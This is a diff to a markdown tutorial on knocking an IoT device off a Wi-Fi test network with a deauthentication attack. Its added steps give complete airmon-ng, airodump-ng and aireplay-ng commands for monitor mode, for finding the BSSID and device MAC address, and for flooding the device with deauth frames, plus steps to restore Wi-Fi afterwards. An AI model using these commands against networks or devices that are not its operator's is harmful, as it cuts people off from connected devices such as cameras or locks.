@@ -12,6 +12,8 @@ One Way to disable an iot device is by disconnecting it from the network. If it 
 
 # How to Attack
 
+0. run `sudo airmon-ng check` and note down the processes to restart them after you're done with the attack(so that you don't have to restart your computer to get back wifi)
+
 1. kill all other processes which currently use your wlan adapter.
 ```
 > sudo airmon-ng check kill
@@ -43,12 +45,13 @@ run the commands
 ```
 > sudo airmon-ng start [wlan adapter]
 ```
-It might be that your old device vanishes and a new one appears. For example `wlp4s0` might change to `wlp4s0mon`. You should check again with `iwconfig`.
+This will put you wlan adapter into monitoring mode.
+It might be that your old device vanishes and a new one appears. For example `wlp4s0` might change to `wlp4s0mon`. You should check again with `iwconfig`, and use the monitor device should it appear.
 ```
 > sudo airodump-ng [wlan adapter]
 ```
 
-this will put your wlan adapter into the monitoring mode and show you a list of all active wlan networks. Note down the bssid and channel of your testnetwork. alternatively you can look up the mac adress of your network on your router. It will look something like this:
+This will show you a list of all active wlan networks. Note down the BSSID and channel(CH) of your testnetwork. alternatively you can look up the mac address of your network on your router. `airodump-ng` will look something like this:
 
 ```
  BSSID              PWR  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
@@ -66,16 +69,27 @@ this will put your wlan adapter into the monitoring mode and show you a list of 
 
 4. identify the device mac adress.
 
-go to your testnetwork router and look up the mac adress of you targed device.
+go to your testnetwork router and look up the mac address of you target device. alternativly you can run `ping [device ip]` and then `arp -a` and the mac address should be listed there.
+
+4.5 optional? step
+
+for me it only worked if you also specify the channel when putting the wlan adapter into monitoring mode, but this might be unnecessary for you:
+```
+sudo airmon-ng stop [WLAN adapter]
+sudo airmon-ng start [WLAN adapter] [Channel]
+```
 
 5. start the wlan deauthentication attack.
+
 ```
 > sudo aireplay-ng -D [WLAN adapter] -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device]
 ```
 the iot device  is now blocked. You can stop the attack with strg-c
 
-To get your wlan back after `sudo airmon-ng check kill` sometimes you might have to restart your pc, very annoying.
-However what you can try is `sudo airmon-ng stop [WLAN adapter]` to put your device back into managed mode, then `sudo service NetworkManager restart` and `sudo service wpa_supplicant restart`.
+6. getting your wifi back
+
+To get your wlan back after `sudo airmon-ng check kill` sometimes you might have to restart your computer.
+However what worked for me is `sudo airmon-ng stop [WLAN adapter]` to put your device back into managed mode, then `sudo service NetworkManager restart` and `sudo service wpa_supplicant restart`, and possibly restarting other services killed by `sudo airmon-ng check kill`
 
 # Troubleshooting
 ## No such BSSID available
